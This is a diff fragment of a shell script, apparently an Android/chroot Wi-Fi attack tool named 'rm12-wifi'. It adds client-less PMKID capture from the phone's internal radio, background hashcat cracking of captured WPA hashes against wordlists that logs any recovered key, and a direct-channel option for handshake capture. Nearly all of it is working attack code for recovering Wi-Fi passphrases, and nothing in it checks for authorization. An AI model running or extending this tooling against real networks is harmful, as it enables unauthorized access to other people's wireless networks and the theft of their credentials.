+    hline="WPA*01*${pmkid}*${tb}*${stamac}*${essidhex}***01"
+    printf '%s\n' "$hline" > "$out"
+    echo ""
+    echo "[OK] PMKID captured by the INTERNAL radio (client-less, managed STA) -> $out $SDCARD_CAP_NOTE"
+    echo "    $hline"
+    echo "    (pmkid=$pmkid  ap=$tb  sta=$stamac  essid=\"$essid\")"
+    if [ "${RM12_AUTOCRACK:-0}" = "1" ]; then
+        [ -z "$wl" ] && wl="$(get_wordlist)"
+        if [ -n "$wl" ]; then pmkid_crack_bg "$out" "$wl" "$nm"
+        else echo "[i] auto-crack on, but no wordlist set (rm12-wifi wordlist)."; fi
+    else
+        echo "[i] Not cracking (auto-crack off). Crack it:  rm12-wifi pmkid-crack \"$out\"   (or set RM12_AUTOCRACK=1)."
+    fi
+    return 0
+}
+
+# Background hashcat crack of a saved PMKID 22000 file. Same CPU guardrails and
+# single-run lock as crack_bg (nice 19, pinned to a couple of cores via taskset
+# when present, serialized) so PMKID + handshake cracks never stack full-CPU
+# runs and the phone UI stays responsive. hashcat -m 22000 uses the PoCL CPU
+# backend present in the chroot; result lands in a log on /sdcard.
+pmkid_crack_bg() {   # hashfile(android .22000) wordlist(chroot) nicename
+    local hf="$1" wl="$2" nm="$3" ts log hj runner ckdir cksheb ckrun cores cpumask
+    [ -f "$hf" ] || { echo "[i] crack skipped (no hash file)"; return 1; }
+    cores="${RM12_CRACK_CORES:-2}"
+    cpumask=$(printf '%x' $(( (1 << cores) - 1 )))
+    if is_chroot; then
+        ckdir="/root/rm12hs"; cksheb="#!/bin/sh"; ckrun=""
+    else
+        ckdir="$RM12_STATE"; cksheb="#!/system/bin/sh"
+        ckrun="chroot $CHROOT /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root TMPDIR=/root/rm12hs "
+    fi
+    mkdir -p "$ckdir" 2>/dev/null
+    ts=$(date +%Y%m%d-%H%M%S)
+    log="$SDCARD_CAP/crack_${nm}_${ts}.log"
+    hj="/root/rm12hs/.pmkidjob_${ts}.22000"
+    cp "$hf" "${HOSTPFX}$hj" 2>/dev/null || return 1
+    runner="$ckdir/.rm12crack_${ts}_$$.sh"
+    {
+        echo "$cksheb"
+        echo "echo \"[pmkid-crack] queued \$(date)  net=$nm\" > '$log'"
+        echo "L=$ckdir/.rm12crack.lock; t=0"
+        echo "while ! mkdir \"\$L\" 2>/dev/null; do t=\$((t+1)); [ \$t -gt 1800 ] && break; sleep 2; done"
+        echo "trap 'rmdir \"\$L\" 2>/dev/null' EXIT INT TERM"
+        echo "echo \"[pmkid-crack] start \$(date)  wordlist=$(basename "$wl")  (cores=$cores nice=19 serialized)\" >> '$log'"
+        case "$wl" in
+            *.gz) echo "${ckrun}sh -c \"zcat '$wl' > /root/rm12hs/.pmwl_${ts}.txt\" 2>/dev/null"
+                  echo "WL=/root/rm12hs/.pmwl_${ts}.txt" ;;
+            *)    echo "WL='$wl'" ;;
+        esac
+        echo "${ckrun}sh -c \"cd /root/rm12hs; command -v taskset >/dev/null 2>&1 && TS='taskset $cpumask' || TS=''; \$TS nice -n 19 hashcat -m 22000 --potfile-disable --quiet -w 1 -o /root/rm12hs/.pmout_${ts}.txt '$hj' \$WL\" >/dev/null 2>&1"
+        echo "KEY=\$(${ckrun}sh -c \"cut -d: -f2- /root/rm12hs/.pmout_${ts}.txt 2>/dev/null\" | head -1)"
+        echo "if [ -n \"\$KEY\" ]; then echo \"[pmkid-crack] KEY FOUND: \$KEY\" >> '$log'; else echo '[pmkid-crack] key not in wordlist' >> '$log'; fi"
+        echo "echo \"[pmkid-crack] done \$(date)\" >> '$log'"
+        echo "${ckrun}sh -c \"rm -f /root/rm12hs/.pmwl_${ts}.txt /root/rm12hs/.pmout_${ts}.txt '$hj'\" 2>/dev/null"
+        echo "rm -f '$runner'"
+    } > "$runner"
+    chmod 755 "$runner" 2>/dev/null
+    if command -v setsid >/dev/null 2>&1; then
+        setsid nice -n 19 sh "$runner" >/dev/null 2>&1 </dev/null &
+    else
+        nohup nice -n 19 sh "$runner" >/dev/null 2>&1 </dev/null &
+    fi
+    echo "[*] Cracking PMKID in background (Wi-Fi/phone stay usable). Result -> $log"
+}
+
+# Crack a saved PMKID hash on demand (background, CPU-guarded). With no arg,
+# lists saved pmkid_*.22000 files and prompts.
+cmd_pmkid_crack() {   # file|name [wordlist]
+    local sel="$1" wl="$2" path nm
+    if [ -z "$sel" ]; then
+        echo "  Saved PMKID hashes in $SDCARD_CAP:"
+        ls -1 "$SDCARD_CAP"/pmkid_*.22000 2>/dev/null | sed 's#.*/#   #' || true
+        printf "  Crack which (full path, or q to cancel): "
+        read -r sel
+        case "$sel" in ""|q|Q) echo "[*] Cancelled."; return 0 ;; esac
+    fi
+    case "$sel" in
+        /*)        path="$sel" ;;
+        *.22000)   path="$sel"; [ -f "$path" ] || path="$SDCARD_CAP/$(basename "$sel")" ;;
+        *)         path="$SDCARD_CAP/$sel" ;;
+    esac
+    [ -f "$path" ] || { echo "[!] PMKID hash not found: $sel"; return 1; }
+    [ -z "$wl" ] && wl="$(get_wordlist)"
+    [ -z "$wl" ] && { echo "[!] No wordlist set. Pick one: rm12-wifi wordlist."; return 1; }
+    nm=$(basename "$path" | sed 's/^pmkid_//; s/_[0-9A-Fa-f-]\{17\}_[0-9-]*\.22000$//')
+    echo "[*] Cracking PMKID: $(basename "$path")"
+    echo "    Wordlist: $wl"
+    pmkid_crack_bg "$path" "$wl" "${nm:-pmkid}"
 }
 
 # Guard before anything can redirect: make sure /dev/null is a real device.
@@ -1378,11 +1776,13 @@ case "${1:-status}" in
     tune)    cmd_tune "$2" ;;
     hop)     cmd_hop "$2" "$3" ;;
     scan-aps)     cmd_scan_aps ;;
-    handshake|hs) cmd_handshake "$2" "$3" ;;
+    handshake|hs) cmd_handshake "$2" "$3" "$4" ;;
     list-hs|handshakes|hs-list) cmd_list_hs ;;
     crack)        cmd_crack "$2" "$3" ;;
     wordlist|wl)  cmd_wordlist "$2" ;;
     hs-check|check) cmd_hs_check "$2" "$3" "$4" ;;
+    pmkid)        cmd_pmkid "$2" "$3" ;;
+    pmkid-crack)  cmd_pmkid_crack "$2" "$3" ;;
     managed) cmd_managed ;;
     phantoms|solo) del_phantom_vifs ;;
     cleanup|panic|stop) cmd_cleanup ;;
@@ -1391,7 +1791,9 @@ case "${1:-status}" in
     ota)     cmd_ota "$2" ;;
     reset)   cmd_reset ;;
     *)
-        echo "Usage: rm12-wifi <status | scan-rank | scan-aps | handshake [ssid|bssid|all] [wordlist] | list-hs | crack [#|cap] [wordlist] | wordlist [path] | hs-check <cap> [bssid] [essid] | mon [auto|ch|freq] [fps] | tx-rate <1-1000> | tune <ch|freq> | hop | health | safety | ota [status|block|unblock] | managed | phantoms | cleanup | reset>"
+        echo "Usage: rm12-wifi <status | scan-rank | scan-aps | handshake [ssid|bssid|all] [channel] [wordlist] | pmkid <ssid|bssid> [wordlist] | pmkid-crack [file] [wordlist] | list-hs | crack [#|cap] [wordlist] | wordlist [path] | hs-check <cap> [bssid] [essid] | mon [auto|ch|freq] [fps] | tx-rate <1-1000> | tune <ch|freq> | hop | health | safety | ota [status|block|unblock] | managed | phantoms | cleanup | reset>"
+        echo "  handshake <bssid> <channel> [wordlist] -- skip the locate-scan and capture directly on a known channel (needed for a 5GHz AP; scan-aps's own survey cannot currently reach 5GHz)."
+        echo "  pmkid <ssid|bssid> -- client-less PMKID from the INTERNAL radio by soliciting the AP as a station (managed mode; no monitor/deauth). Only works on APs that emit a PMKID."
         exit 1
         ;;
 esac
